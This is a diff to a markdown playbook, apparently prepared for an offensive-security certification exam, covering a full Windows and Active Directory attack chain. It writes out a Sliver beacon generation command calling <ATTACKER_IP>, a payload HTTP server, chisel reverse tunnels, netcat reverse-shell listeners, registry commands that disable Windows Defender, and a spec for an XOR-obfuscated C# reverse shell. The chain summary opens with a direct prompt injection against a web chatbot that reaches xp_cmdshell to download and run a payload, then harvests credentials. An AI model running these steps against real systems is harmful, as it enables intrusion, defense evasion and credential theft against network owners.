@@ -75,7 +75,7 @@ Applies to **every Windows step in this chain** (SSH sessions, `xp_cmdshell`, Wi
 | Attacker Kali | `<ATTACKER_IP>` (tun0) |
 | Payload HTTP server | `python3 -m http.server 443` on Kali |
 | Chisel server | `chisel server --reverse -p <CHISEL_PORT>` on Kali |
-| Sliver beacon C2 | `http://<ATTACKER_IP>:<C2_PORT>` |
+| Sliver beacon C2 | `http://<ATTACKER_IP>:<C2_PORT>` (lab instance; exam default is mTLS on 8888 - see `collection/c2-sliver.md`) |
 | Reverse shell listeners | `5986` (matches WinRM HTTPS), `5985` (WinRM HTTP) |
 | SOCKS tunnels | `<SOCKS_PORT1>` (DMZ/DB), `<SOCKS_PORT2>` (dev DB), `<SOCKS_PORT3>` (internal client) — separate proxychains conf per tunnel (`/etc/proxychains_<SOCKS_PORT2>.conf`, `/etc/proxychains_<SOCKS_PORT3>.conf`) |
 | MSSQL | port `1433` |
@@ -102,6 +102,15 @@ RoE priorities: **stealth** (SOC actively monitors; blend with legitimate traffi
 
 ## 2. Payload Arsenal & Delivery Infrastructure
 
+> **EXAM-DAY PRECEDENCE (C2 + packing)**: the commands in this section are the
+> Module 11 course-lab walkthrough. For the live exam, `collection/c2-sliver.md`
+> (minimal C2: mTLS listener, beacon generation, beacon -> session) and
+> `collection/payload-zero-loader.md` (packer: `Encrypt.py` + `build.bat` on the
+> Windows dev VM, HTTPS staging on port 8443) OVERRIDE the lab commands below.
+> Do NOT mix pipelines: zero-loader expects its payload staged over HTTPS on
+> 8443, not this section's `python3 -m http.server 443`; the lab XOR/mingw
+> loader below is superseded by zero-loader on exam day.
+>
 > **PRE-STAGE BEFORE EXAM DAY — the payload arsenal sources are NOT included in this skill.** Write or pre-stage these before the exam; only their required I/O behavior is specified here:
 > - **C# shell generator** (lab usage: `gen_cs_shell.sh <interface> <port> [outdir]`): takes a listener interface + port, emits a `.cs` reverse shell whose connection strings (listener host/port) are XOR-obfuscated in the source and deobfuscated at runtime, spawning an interactive `cmd.exe` reverse shell back to the listener; prints the XOR key; compile with Mono (`mcs`). Any equivalent generator works.
 > - **XOR encryptor** (lab usage: `xor_encrypt.py <shellcode.bin> -o <out.h>`): XOR-encrypts raw shellcode with a random 16-byte key, emits a C header with the encrypted bytes + key.
@@ -123,7 +132,7 @@ offsec@kali:~$ mcs -out:./payloads/svc.exe ./payloads/shell.cs
 **Payload 2 — Sliver beacon** (persistent C2; any framework generating raw shellcode works: Havoc, Covenant, Cobalt Strike):
 
 ```bash
-[server] sliver > generate beacon -b http://<ATTACKER_IP>:<C2_PORT> --seconds 60 --jitter 10 --os windows --arch amd64 --format shellcode --save ./payloads/beacon.bin
+[server] sliver > generate beacon --http <ATTACKER_IP>:<C2_PORT> --seconds 60 --jitter 10 --os windows --arch amd64 --format shellcode --save ./payloads -N beacon
 [*] Symbol obfuscation is enabled
 [*] Encoding shellcode with shikata ga nai ... success!
 [*] Implant saved to <PAYLOAD_DIR>/beacon.bin
@@ -242,6 +251,12 @@ C:\Windows\System32>%LOCALAPPDATA%\Temp\msedgeupdate.exe client <ATTACKER_IP>:<C
 **One proxychains config file per chisel tunnel** (default profile = port `<SOCKS_PORT1>` for this DMZ tunnel).
 
 Disable Windows Defender and deploy Sliver beacon (`RuntimeBroker.exe`):
+
+> **EXAM-DAY RULE (overrides the lab steps below):** per `collection/priv-esc.md`
+> stealth rules and the AGENTS.md hard rule to avoid destructive actions, never
+> disable security tooling without a documented restore step, and prefer
+> packing the beacon with zero-loader (`collection/payload-zero-loader.md`)
+> instead of dropping a raw binary. The lab commands below are course material.
 
 ```powershell
 PS C:\> reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /f
@@ -1125,7 +1140,7 @@ Enter passphrase for key 'loot/da_id_ed25519': **********
 
 ## 14. Attack Chain Summary (order of operations)
 
-1. **Recon tooling (PRE-STAGED before exam day — section 2 PRE-STAGE block; script names below are lab instances)**: C# shell generator + `mcs` → `svc.exe`/`UpdateService.exe`; Sliver `generate beacon ... --format shellcode` → XOR encryptor → `shellcode.h` → `x86_64-w64-mingw32-gcc` loader → `beacon.exe`/`RuntimeBroker.exe`; `python3 -m http.server 443` + `chisel server --reverse -p <CHISEL_PORT>`.
+1. **Recon tooling (PRE-STAGED before exam day — section 2 PRE-STAGE block; script names below are lab instances)**: C# shell generator + `mcs` → `svc.exe`/`UpdateService.exe`; Sliver `generate beacon ... --format shellcode` → XOR encryptor → `shellcode.h` → `x86_64-w64-mingw32-gcc` loader → `beacon.exe`/`RuntimeBroker.exe`; `python3 -m http.server 443` + `chisel server --reverse -p <CHISEL_PORT>`. EXAM-DAY: C2 + packing per `collection/c2-sliver.md` + `collection/payload-zero-loader.md` override this lab pipeline (do not mix).
 2. **Initial foothold (AI vector 1 — direct prompt injection, AML.T0051.000)**: web portal chatbot → `POST /api/chat` → `SQLTest` tool → `sp_configure`/`xp_cmdshell` → download + execute `UpdateService.exe` → shell as `<DMZ_NB>\<DMZ_SVC_USER>` on <DB_HOST> (listener `rlwrap nc -nlvp 5986`). Alternative pivots from the same AI foothold (section 3 patterns): post-validation integration-token abuse; SSRF via the endpoint's fetch tool.
 3. **DMZ post-exploitation**: chisel `R:socks` (tunnel `<SOCKS_PORT1>`) → disable Defender (`reg add ... DisableAntiSpyware`, `Set-MpPreference`) → beacon → `DirectorySearcher` enum (computers, `trustedDomain` → `dev.<DOMAIN>`) → `Invoke-Command` on <WEB_HOST> → `appsettings.json` → `<DMZ_SVC_USER>` / `<PASSWORD>` → <RD_GW_HOST> SPNs (`TERMSRV/` = RD Gateway, `WSMAN/` = WinRM) → RAP policy (`<DEV_CLIENT_GROUP>@<DEV_NB>`, port 3389) → `<REMOTE_ACCESS_GROUP>` (`GenericWrite` for <DMZ_SVC_USER>) → add self via LDAP `member` property → disable `xp_cmdshell` again.
 4. **RDS Gateway pivot**: `proxychains xfreerdp3 /v:<DEV_CLIENT1>.dev.<DOMAIN> ... /gateway:g:<RD_GW_HOST>.dmz.<DOMAIN> ... /drive:payloads,"./payloads"` (`\\tsclient\payloads`).
